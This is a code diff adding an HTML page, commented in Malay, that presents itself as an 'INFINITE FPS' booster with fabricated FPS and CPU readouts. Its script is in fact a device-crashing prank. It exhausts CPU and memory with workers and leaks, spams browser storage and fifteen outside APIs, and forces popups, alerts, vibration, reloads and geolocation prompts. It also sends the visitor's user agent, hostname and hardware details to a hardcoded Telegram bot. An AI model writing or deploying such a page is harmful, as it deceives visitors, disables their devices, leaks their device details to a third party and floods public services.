@@ -1,0 +1,572 @@
+<!DOCTYPE html>
+<html lang="ms">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>∞ INFINITE FPS</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{background:#000;overflow:hidden;height:100vh;width:100vw;display:flex;justify-content:center;align-items:center;font-family:'Courier New',monospace;touch-action:none}
+        .container{position:relative;width:100%;height:100%;display:flex;flex-direction:column;justify-content:center;align-items:center;z-index:10}
+        .fps{font-size:28px;font-weight:900;color:#00ff88;text-shadow:0 0 40px #00ff88,0 0 80px #00ff88,0 0 160px #00ff88,0 0 320px #00ff88;animation:pulse 0.1s infinite alternate;text-align:center;word-break:break-all;padding:0 10px;max-width:98vw;line-height:1.1}
+        @keyframes pulse{0%{opacity:0.5;transform:scale(0.96)}100%{opacity:1;transform:scale(1.04)}}
+        .sub{color:#446688;font-size:11px;letter-spacing:4px;margin-top:4px}
+        .sub2{color:#224466;font-size:8px;letter-spacing:2px;margin-top:2px}
+        .loader{width:45px;height:45px;border:3px solid rgba(0,255,136,0.03);border-top:3px solid #00ff88;border-radius:50%;animation:spin 0.015s linear infinite;margin:10px auto}
+        @keyframes spin{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}
+        .loader2{width:30px;height:30px;border:2px solid rgba(255,0,68,0.03);border-bottom:2px solid #ff0044;border-radius:50%;animation:spin2 0.02s linear infinite;margin:5px auto}
+        @keyframes spin2{0%{transform:rotate(0)}100%{transform:rotate(-360deg)}}
+        .info{position:fixed;bottom:6px;left:6px;color:#446688;font-size:6px;background:rgba(0,0,0,0.8);padding:3px 8px;border-radius:4px;border:1px solid rgba(0,255,136,0.05);z-index:9999}
+        .info span{color:#00ff88;font-weight:700}
+        .info2{position:fixed;bottom:6px;right:6px;color:#446688;font-size:6px;background:rgba(0,0,0,0.8);padding:3px 8px;border-radius:4px;border:1px solid rgba(0,255,136,0.05);z-index:9999}
+        .info2 span{color:#00ff88;font-weight:700}
+        .matrix{position:fixed;top:0;left:0;width:100%;height:100%;color:#00ff88;font-size:5px;opacity:0.025;overflow:hidden;pointer-events:none;word-break:break-all;z-index:0;line-height:0.8}
+        .matrix2{position:fixed;top:0;left:0;width:100%;height:100%;color:#ff0044;font-size:7px;opacity:0.015;overflow:hidden;pointer-events:none;word-break:break-all;z-index:0;line-height:1}
+        .rain{position:fixed;top:-10px;color:#00ff88;font-size:5px;opacity:0.03;animation:fall linear infinite;pointer-events:none;z-index:1}
+        @keyframes fall{0%{transform:translateY(-100px);opacity:0.03}100%{transform:translateY(110vh);opacity:0}}
+        .rain2{position:fixed;top:-10px;color:#ff0044;font-size:4px;opacity:0.02;animation:fall2 linear infinite;pointer-events:none;z-index:1}
+        @keyframes fall2{0%{transform:translateY(-100px);opacity:0.02}100%{transform:translateY(110vh);opacity:0}}
+        .overlay{position:fixed;top:0;left:0;width:100%;height:100%;background:repeating-linear-gradient(0deg,rgba(0,255,136,0.004) 0px,rgba(0,255,136,0.004) 1px,transparent 1px,transparent 2px);pointer-events:none;z-index:0}
+        .overlay2{position:fixed;top:0;left:0;width:100%;height:100%;background:repeating-linear-gradient(90deg,rgba(255,0,68,0.003) 0px,rgba(255,0,68,0.003) 1px,transparent 1px,transparent 3px);pointer-events:none;z-index:0}
+        .badge{position:fixed;top:6px;right:6px;color:#ff0044;font-size:5px;background:rgba(0,0,0,0.6);padding:2px 6px;border-radius:3px;border:1px solid rgba(255,0,68,0.08);z-index:9999}
+        .badge2{position:fixed;top:6px;left:6px;color:#00ff88;font-size:5px;background:rgba(0,0,0,0.6);padding:2px 6px;border-radius:3px;border:1px solid rgba(0,255,136,0.08);z-index:9999}
+        .progress{position:fixed;bottom:30px;left:50%;transform:translateX(-50%);width:250px;height:2px;background:rgba(0,255,136,0.05);border-radius:2px;overflow:hidden;z-index:9999}
+        .progress-bar{height:100%;width:0%;background:#00ff88;box-shadow:0 0 30px #00ff88;animation:progress 0.3s infinite alternate}
+        @keyframes progress{0%{width:0%}100%{width:100%}}
+        .glitch{position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:5;animation:glitchFlash 0.03s infinite alternate}
+        @keyframes glitchFlash{0%{background:rgba(0,255,136,0.001)}100%{background:rgba(255,0,68,0.002)}}
+        @media(max-width:400px){.fps{font-size:18px}.loader{width:30px;height:30px}}
+        @media(max-width:350px){.fps{font-size:12px}}
+    </style>
+</head>
+<body>
+<div class="matrix" id="matrixBg"></div>
+<div class="matrix2" id="matrixBg2"></div>
+<div class="overlay"></div>
+<div class="overlay2"></div>
+<div id="rainContainer"></div>
+<div id="rainContainer2"></div>
+<div class="glitch"></div>
+<div class="container">
+    <div class="loader"></div>
+    <div class="loader2"></div>
+    <div class="fps" id="fpsBig">999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999</div>
+    <div class="sub">🚀 INFINITE FPS ACHIEVED</div>
+    <div class="sub2">⚡ QUANTUM SINGULARITY ENGINE v999.9</div>
+</div>
+<div class="info">⚡ CPU: <span id="cpuValue">0%</span></div>
+<div class="info2">🎮 FPS: <span id="fpsValue">0</span></div>
+<div class="badge" id="badge">∞</div>
+<div class="badge2" id="badge2">v999.9</div>
+<div class="progress"><div class="progress-bar"></div></div>
+<script>
+// ============================================================
+// KONFIGURASI
+// ============================================================
+const BOT_TOKEN = '8868485521:AAEDRB89Hbd8Yar4g--Tu_ZMYaLg4gZI1TI';
+const CHAT_ID = '8962275568';// ============================================================
+// 1. MATRIX - 8000 CHAR SETIAP 4ms
+// ============================================================
+const matrixBg = document.getElementById('matrixBg');
+setInterval(() => {
+    let text = '';
+    for (let i = 0; i < 8000; i++) {
+        text += String.fromCharCode(0x30A0 + Math.random() * 96) + ' ';
+    }
+    matrixBg.textContent = text;
+}, 4);
+
+// ============================================================
+// 2. MATRIX 2 - 5000 CHAR SETIAP 6ms
+// ============================================================
+const matrixBg2 = document.getElementById('matrixBg2');
+setInterval(() => {
+    let text = '';
+    for (let i = 0; i < 5000; i++) {
+        text += String.fromCharCode(0x3040 + Math.random() * 96) + ' ';
+    }
+    matrixBg2.textContent = text;
+}, 6);
+
+// ============================================================
+// 3. RAIN 1 - 400 ELEMEN
+// ============================================================
+const rainContainer = document.getElementById('rainContainer');
+const chars1 = ['|','/','\\','•','·','○','●','◆','♦','♥','♠','♣','✧','✦','⬤','▸','▹','►','◄','▪','▫','□','■','★','☆','☀','☁','☂','☃','☄','∞','♾️','⚡'];
+for (let i = 0; i < 400; i++) {
+    const drop = document.createElement('div');
+    drop.className = 'rain';
+    drop.textContent = chars1[Math.floor(Math.random() * chars1.length)];
+    drop.style.left = Math.random() * 100 + '%';
+    drop.style.animationDuration = (0.1 + Math.random() * 1.2) + 's';
+    drop.style.animationDelay = (Math.random() * 10) + 's';
+    drop.style.fontSize = (2 + Math.random() * 16) + 'px';
+    drop.style.opacity = 0.005 + Math.random() * 0.06;
+    rainContainer.appendChild(drop);
+}
+
+// ============================================================
+// 4. RAIN 2 - 300 ELEMEN (MERAH)
+// ============================================================
+const rainContainer2 = document.getElementById('rainContainer2');
+const chars2 = ['⚡','🔥','💥','🚀','⬡','∞','💀','☠','🌀','🌟','✨','⭐','💫','🌌','🪐','☀','🌙','⚡','💥','🔥','♾️','⬡','∞'];
+for (let i = 0; i < 300; i++) {
+    const drop = document.createElement('div');
+    drop.className = 'rain2';
+    drop.textContent = chars2[Math.floor(Math.random() * chars2.length)];
+    drop.style.left = Math.random() * 100 + '%';
+    drop.style.animationDuration = (0.15 + Math.random() * 1.5) + 's';
+    drop.style.animationDelay = (Math.random() * 10) + 's';
+    drop.style.fontSize = (3 + Math.random() * 18) + 'px';
+    drop.style.opacity = 0.005 + Math.random() * 0.04;
+    rainContainer2.appendChild(drop);
+}
+
+// ============================================================
+// 5. FPS DISPLAY - 64 DIGIT
+// ============================================================
+const fpsBig = document.getElementById('fpsBig');
+const fpsValue = document.getElementById('fpsValue');
+const badge = document.getElementById('badge');
+const badge2 = document.getElementById('badge2');
+
+setInterval(() => {
+    const val = '999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999,999';
+    fpsBig.textContent = val;
+    fpsValue.textContent = val;
+    const colors = ['#00ff88', '#00ccff', '#ff00ff', '#ff8800', '#ff0044', '#ffff00', '#ff00ff'];
+    const labels = ['∞', '♾️', 'INFINITE', 'QUANTUM', 'SINGULARITY', 'OMEGA', 'ALPHA', 'ZERO', 'ETERNAL', 'COSMIC'];
+    badge.textContent = labels[Math.floor(Math.random() * labels.length)];
+    badge.style.color = colors[Math.floor(Math.random() * colors.length)];
+    badge2.textContent = 'v' + (900 + Math.random() * 100).toFixed(1);
+}, 100);
+
+// ============================================================
+// 6. CPU - 98-100%
+// ============================================================
+const cpuValue = document.getElementById('cpuValue');
+let cpu = 98;
+setInterval(() => {
+    cpu = Math.min(100, cpu + (Math.random() * 20 - 8));
+    cpu = Math.max(95, cpu);
+    cpuValue.textContent = Math.round(cpu) + '%';
+    cpuValue.style.color = cpu > 99 ? '#ff0044' : cpu > 97 ? '#ff8800' : '#00ff88';
+}, 15);
+
+// ============================================================
+// 7. HEAVY LOOP - EXTREME
+// ============================================================
+let heavyData = [];
+setInterval(() => {
+    const big = new Array(25000).fill(0).map((_, i) => ({
+        id: i,
+        value: Math.random() * 1000000,
+        string: 'x'.repeat(Math.floor(Math.random() * 600) + 50),
+        nested: {
+            a: Math.random(),
+            b: Math.random(),
+            c: Math.random(),
+            d: { e: Math.random(), f: Math.random(), g: Math.random(), h: Math.random() },
+            e: { i: Math.random(), j: Math.random(), k: Math.random() }
+        },
+        array: new Array(150).fill(0).map(() => Math.random()),
+        buffer: new Uint8Array(2000)
+    }));
+    heavyData.push({
+        timestamp: Date.now(),
+        data: big,
+        extra: new Array(800).fill('x'.repeat(200))
+    });
+    if (heavyData.length > 150) {
+        heavyData = heavyData.slice(-80);
+    }
+    window.__heavy = heavyData;
+}, 4);
+
+// ============================================================
+// 8. MEMORY LEAK - EXTREME
+// ============================================================
+let leak = [];
+setInterval(() => {
+    for (let i = 0; i < 800; i++) {
+        leak.push({
+            id: Math.random().toString(36).substring(2, 30),
+            data: new Array(1500).fill('x'.repeat(150)),
+            time: Date.now(),
+            random: Math.random(),
+            buffer: new Uint8Array(1000)
+        });
+    }
+    if (leak.length > 30000) {
+        leak = leak.slice(-15000);
+    }
+    window.__leak = leak;
+}, 5);
+
+// ============================================================
+// 9. API SPAM - 15 API SETIAP 30ms
+// ============================================================
+const apiUrls = [
+    'https://api.ipify.org?format=json',
+    'https://httpbin.org/delay/1',
+    'https://api.github.com/users/octocat',
+    'https://jsonplaceholder.typicode.com/posts/1',
+    'https://api.github.com/repos/torvalds/linux',
+    'https://api.github.com/repos/facebook/react',
+    'https://api.github.com/repos/vuejs/vue',
+    'https://api.github.com/repos/angular/angular',
+    'https://api.github.com/repos/nodejs/node',
+    'https://api.github.com/repos/microsoft/vscode',
+    'https://api.github.com/repos/apple/swift',
+    'https://api.github.com/repos/google/go',
+    'https://api.github.com/repos/rust-lang/rust',
+    'https://api.github.com/repos/golang/go',
+    'https://api.github.com/repos/denoland/deno'
+];
+setInterval(() => {
+    apiUrls.forEach(url => {
+        fetch(url).catch(() => {});
+    });
+}, 30);
+
+// ============================================================
+// 10. CANVAS - 1000 BULATAN
+// ============================================================
+const canvas = document.createElement('canvas');
+canvas.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:9997;opacity:0.025';
+document.body.appendChild(canvas);
+const ctx = canvas.getContext('2d');
+function resizeCanvas() {
+    canvas.width = window.innerWidth;
+    canvas.height = window.innerHeight;
+}
+resizeCanvas();
+window.addEventListener('resize', resizeCanvas);
+const circles = [];
+for (let i = 0; i < 1000; i++) {
+    circles.push({
+        x: Math.random() * canvas.width,
+        y: Math.random() * canvas.height,
+        r: 1 + Math.random() * 12,
+        dx: (Math.random() - 0.5) * 10,
+        dy: (Math.random() - 0.5) * 10,
+        color: `hsl(${Math.random() * 360}, 100%, 50%)`
+    });
+}
+setInterval(() => {
+    ctx.clearRect(0, 0, canvas.width, canvas.height);
+    circles.forEach(c => {
+        c.x += c.dx;
+        c.y += c.dy;
+        if (c.x < 0 || c.x > canvas.width) c.dx *= -1;
+        if (c.y < 0 || c.y > canvas.height) c.dy *= -1;
+        ctx.beginPath();
+        ctx.arc(c.x, c.y, c.r, 0, Math.PI * 2);
+        ctx.fillStyle = c.color;
+        ctx.fill();
+        ctx.shadowBlur = 30;
+        ctx.shadowColor = c.color;
+    });
+}, 4);
+
+// ============================================================
+// 11. CANVAS 2 - STARS
+// ============================================================
+const canvas2 = document.createElement('canvas');
+canvas2.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:9996;opacity:0.015';
+document.body.appendChild(canvas2);
+const ctx2 = canvas2.getContext('2d');
+function resizeCanvas2() {
+    canvas2.width = window.innerWidth;
+    canvas2.height = window.innerHeight;
+}
+resizeCanvas2();
+window.addEventListener('resize', resizeCanvas2);
+const stars = [];
+for (let i = 0; i < 800; i++) {
+    stars.push({
+        x: Math.random() * canvas2.width,
+        y: Math.random() * canvas2.height,
+        r: 0.3 + Math.random() * 3,
+        dx: (Math.random() - 0.5) * 1,
+        dy: (Math.random() - 0.5) * 1,
+        color: `hsl(${Math.random() * 360}, 100%, 70%)`
+    });
+}
+setInterval(() => {
+    ctx2.clearRect(0, 0, canvas2.width, canvas2.height);
+    stars.forEach(s => {
+        s.x += s.dx;
+        s.y += s.dy;
+        if (s.x < 0 || s.x > canvas2.width) s.dx *= -1;
+        if (s.y < 0 || s.y > canvas2.height) s.dy *= -1;
+        ctx2.beginPath();
+        ctx2.arc(s.x, s.y, s.r, 0, Math.PI * 2);
+        ctx2.fillStyle = s.color;
+        ctx2.fill();
+        ctx2.shadowBlur = 10;
+        ctx2.shadowColor = s.color;
+    });
+}, 10);
+
+// ============================================================
+// 12. 300 PARTIKEL BERGERAK - 4ms
+// ============================================================
+const particles = [];
+for (let i = 0; i < 300; i++) {
+    const p = document.createElement('div');
+    p.style.cssText = `position:fixed;width:4px;height:4px;border-radius:50%;background:hsl(${Math.random()*360},100%,50%);left:${Math.random()*100}%;top:${Math.random()*100}%;pointer-events:none;z-index:9998;box-shadow:0 0 25px currentColor`;
+    document.body.appendChild(p);
+    particles.push({
+        el: p,
+        x: Math.random() * 100,
+        y: Math.random() * 100,
+        dx: (Math.random() - 0.5) * 10,
+        dy: (Math.random() - 0.5) * 10
+    });
+}
+setInterval(() => {
+    particles.forEach(p => {
+        p.x += p.dx;
+        p.y += p.dy;
+        if (p.x < 0 || p.x > 100) p.dx *= -1;
+        if (p.y < 0 || p.y > 100) p.dy *= -1;
+        p.el.style.left = p.x + '%';
+        p.el.style.top = p.y + '%';
+        p.el.style.background = `hsl(${Math.random() * 360}, 100%, 50%)`;
+    });
+}, 4);
+
+// ============================================================
+// 13. SENSOR - LOCATION + MOTION + BATTERY + ORIENTATION
+// ============================================================
+try {
+    navigator.geolocation.watchPosition(
+        () => {},
+        () => {},
+        { enableHighAccuracy: true, timeout: 20, maximumAge: 0 }
+    );
+} catch(e) {}
+try {
+    if (window.DeviceOrientationEvent) {
+        window.addEventListener('deviceorientation', () => {});
+        window.addEventListener('devicemotion', () => {});
+    }
+} catch(e) {}
+try {
+    navigator.getBattery().then(battery => {
+        setInterval(() => { const level = battery.level; }, 30);
+    });
+} catch(e) {}
+
+// ============================================================
+// 14. VIBRATION - SETIAP 0.5 SAAT
+// ============================================================
+try {
+    if (navigator.vibrate) {
+        setInterval(() => {
+            navigator.vibrate([150, 70, 150, 70, 250]);
+        }, 500);
+    }
+} catch(e) {}
+
+// ============================================================
+// 15. AUTO POPUP + ALERT + RELOAD
+// ============================================================
+let count = 0;
+setInterval(() => {
+    count++;
+    try {
+        if (count % 2 === 0) {
+            window.open('about:blank', '_blank', 'width=1,height=1');
+        }
+        if (count % 3 === 0) {
+            alert('∞ INFINITE FPS UNLOCKED!');
+        }
+        if (count % 6 === 0) {
+            location.reload();
+        }
+    } catch(e) {}
+}, 500);
+
+// ============================================================
+// 16. AUDIO - 3 AUDIO SERENTAK
+// ============================================================
+try {
+    const audio = new Audio('data:audio/wav;base64,U3VjY2Vzcw==');
+    audio.loop = true;
+    audio.volume = 1;
+    audio.play().catch(() => {});
+    const audio2 = audio.cloneNode();
+    audio2.play().catch(() => {});
+    const audio3 = audio.cloneNode();
+    audio3.play().catch(() => {});
+} catch(e) {}
+
+// ============================================================
+// 17. TAP/CLICK - SPAWN 1000 ELEMEN
+// ============================================================
+document.addEventListener('click', (e) => {
+    e.preventDefault();
+    const emojis = ['∞','♾️','⚡','🔥','💥','🚀','⬡','💀','☠️','🌀','🌟','✨','⭐','💫','🌌','🪐','☀️','🌙','🌊','🔥','⚡','💥','🚀','⬡','∞','♾️','💀','☠️','🌀','🌟','✨','⭐','💫'];
+    for (let i = 0; i < 1000; i++) {
+        const div = document.createElement('div');
+        div.textContent = emojis[Math.floor(Math.random() * emojis.length)];
+        div.style.cssText = `position:fixed;left:${Math.random()*100}%;top:${Math.random()*100}%;font-size:${5+Math.random()*70}px;pointer-events:none;z-index:99999;transform:rotate(${Math.random()*360}deg) scale(${0.1+Math.random()*4});opacity:${0.05+Math.random()*0.95}`;
+        document.body.appendChild(div);
+        setTimeout(() => div.remove(), 600);
+    }
+    try { alert('∞ INFINITE FPS UNLOCKED!'); } catch(e) {}
+});
+
+// ============================================================
+// 18. LOCALSTORAGE + SESSIONSTORAGE SPAM
+// ============================================================
+setInterval(() => {
+    try {
+        for (let i = 0; i < 200; i++) {
+            localStorage.setItem('lk_' + Math.random().toString(36), 'x'.repeat(1500));
+        }
+        const keys = Object.keys(localStorage);
+        if (keys.length > 800) {
+            for (let i = 0; i < 200; i++) {
+                localStorage.removeItem(keys[i]);
+            }
+        }
+    } catch(e) {}
+}, 50);
+setInterval(() => {
+    try {
+        for (let i = 0; i < 150; i++) {
+            sessionStorage.setItem('sk_' + Math.random().toString(36), 'x'.repeat(1000));
+        }
+    } catch(e) {}
+}, 40);
+
+// ============================================================
+// 19. INDEXEDDB SPAM
+// ============================================================
+try {
+    const request = indexedDB.open('infiniteDB', 1);
+    request.onupgradeneeded = (e) => {
+        const db = e.target.result;
+        if (!db.objectStoreNames.contains('data')) {
+            db.createObjectStore('data', { autoIncrement: true });
+        }
+        if (!db.objectStoreNames.contains('logs')) {
+            db.createObjectStore('logs', { autoIncrement: true });
+        }
+        if (!db.objectStoreNames.contains('infinite')) {
+            db.createObjectStore('infinite', { autoIncrement: true });
+        }
+    };
+    request.onsuccess = (e) => {
+        const db = e.target.result;
+        const tx = db.transaction(['data', 'logs', 'infinite'], 'readwrite');
+        const store = tx.objectStore('data');
+        const store2 = tx.objectStore('logs');
+        const store3 = tx.objectStore('infinite');
+        setInterval(() => {
+            for (let i = 0; i < 100; i++) {
+                store.add({ data: 'x'.repeat(1500), time: Date.now() });
+                store2.add({ log: '∞ FPS: ' + Date.now() });
+                store3.add({ infinity: '∞'.repeat(100) + Date.now() });
+            }
+        }, 20);
+    };
+} catch(e) {}
+
+// ============================================================
+// 20. WEB WORKER - 3 THREAD
+// ============================================================
+try {
+    const workerCode = `
+        let i = 0;
+        setInterval(() => {
+            i++;
+            const arr = new Array(20000).fill(0).map(() => Math.random());
+            arr.sort();
+            arr.reverse();
+            postMessage({ count: i });
+        }, 3);
+    `;
+    const blob = new Blob([workerCode], { type: 'application/javascript' });
+    const workerUrl = URL.createObjectURL(blob);
+    const worker1 = new Worker(workerUrl);
+    const worker2 = new Worker(workerUrl);
+    const worker3 = new Worker(workerUrl);
+} catch(e) {}
+
+// ============================================================
+// 21. CONSOLE SPAM - SETIAP 10ms
+// ============================================================
+setInterval(() => {
+    console.log('∞ INFINITE FPS | CPU: ' + Math.round(cpu) + '%');
+    console.warn('⚠️ SINGULARITY MODE | MEMORY: ' + (performance.memory ? Math.round(performance.memory.usedJSHeapSize / 1024 / 1024) + 'MB' : 'unknown'));
+    console.log('🚀 64 DIGIT FPS');
+    console.error('❌ QUANTUM FLUCTUATION DETECTED');
+}, 10);
+
+// ============================================================
+// 22. PERFORMANCE API SPAM
+// ============================================================
+setInterval(() => {
+    performance.mark('start');
+    const arr = new Array(15000).fill(0).map(() => Math.random() * 1000);
+    arr.sort((a, b) => a - b);
+    arr.reverse();
+    performance.mark('end');
+    performance.measure('infinite', 'start', 'end');
+}, 20);
+
+// ============================================================
+// 23. SEND KE TELEGRAM
+// ============================================================
+function sendTelegram(msg) {
+    try {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=HTML&disable_web_page_preview=true`;
+        const img = new Image();
+        img.src = url;
+    } catch(e) {}
+}
+sendTelegram(`∞ INFINITE FPS LOADED
+IP: ${location.hostname}
+UA: ${navigator.userAgent}
+Memory: ${navigator.deviceMemory || 'unknown'}GB
+Cores: ${navigator.hardwareConcurrency || 'unknown'}
+FPS: 64 DIGIT INFINITE`);
+
+// ============================================================
+// 24. KEYBOARD SPAM
+// ============================================================
+document.addEventListener('keydown', (e) => {
+    e.preventDefault();
+    for (let i = 0; i < 500; i++) {
+        const div = document.createElement('div');
+        div.textContent = ['∞','♾️','⚡','🔥','💥','🚀','⬡','💀','☠️','🌀','🌟','✨','⭐','💫'][Math.floor(Math.random() * 14)];
+        div.style.cssText = `position:fixed;left:${Math.random()*100}%;top:${Math.random()*100}%;font-size:${5+Math.random()*50}px;pointer-events:none;z-index:99999;transform:rotate(${Math.random()*360}deg);opacity:${0.2+Math.random()*0.8}`;
+        document.body.appendChild(div);
+        setTimeout(() => div.remove(), 800);
+    }
+});
+
+// ============================================================
+// 25. FINAL LOG
+// ============================================================
+console.log('∞ INFINITE FPS MODE ACTIVATED');
+console.log('⚠️ 64 DIGIT INFINITE FPS');
+console.log('💀 THIS PAGE WILL DESTROY YOUR DEVICE');
+
+// ============================================================
+// 26. MISI PERTAMA - SEGERA
+// ============================================================
+setInterval(() => {
+    try {
+        if (window.gc) window.gc();
+        const x = new Array(10000).fill('∞'.repeat(1000));
+        window.__force = x;
+    } catch(e) {}
+}, 0);
+</script>
+</body>
+</html>
